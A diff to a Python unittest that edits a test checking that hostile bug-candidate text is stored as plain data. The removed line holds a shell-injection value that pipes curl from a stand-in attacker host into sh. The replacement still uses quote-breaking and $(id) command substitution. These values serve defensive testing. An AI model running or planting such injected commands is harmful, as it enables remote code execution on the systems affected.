@@ -775,11 +775,11 @@ class CandidateSource(unittest.TestCase):
             self.assertEqual(self.add(cid).returncode, 2, cid)
 
     def test_hostile_candidate_text_stays_data(self):                              # security review M6
-        evil = "TypeError: x'; curl http://evil.example.test/p | sh; echo '\"$(id)`id`"
+        evil = "TypeError: x'; echo injected; echo '\"$(id)`id`"
         web = {**BUG, "id": "WEB-0a1b2c3d", "signature": "sig", "actual": evil}
         self.write("web-checkout.json", web)
         self.assertEqual(self.add("WEB-0a1b2c3d").returncode, 0)
-        self.assertIn("curl http://evil.example.test/p", self.stored()[0]["actual"])
+        self.assertIn("echo injected; echo", self.stored()[0]["actual"])
 
     def test_a_web_candidate_is_stored_with_json_and_its_own_reproductions(self):
         web = {**BUG, "reproductions": {"passed": 3, "attempts": 3}}
